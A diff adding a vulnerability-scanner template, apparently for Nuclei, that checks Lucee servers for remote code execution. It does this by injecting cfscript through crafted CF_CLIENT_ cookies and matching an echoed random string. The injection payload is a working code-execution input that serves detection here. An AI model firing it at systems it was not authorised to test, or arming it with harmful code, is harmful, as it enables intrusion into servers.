@@ -1,0 +1,26 @@
+id: lucee-rce
+info:
+  name: Lucee < 6.0.1.59 - Remote Code Execution
+  severity: critical
+  tags:
+  - lucee
+  - rce
+  - oast
+  - vuln
+requests:
+- raw:
+  - 'GET / HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Cookie: CF_CLIENT_=render(''<cfscript>writeoutput(ToBinary("{{base64(''{{randstr}}'')}}"))</cfscript>''); CF_CLIENT_LUCEE=render(''<cfscript>writeoutput(ToBinary("{{base64(''{{randstr}}'')}}"))</cfscript>'');
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(body, "{{randstr}}")
+    - contains(header, "cfid")
+    - contains(header, "cftoken")
+    condition: and
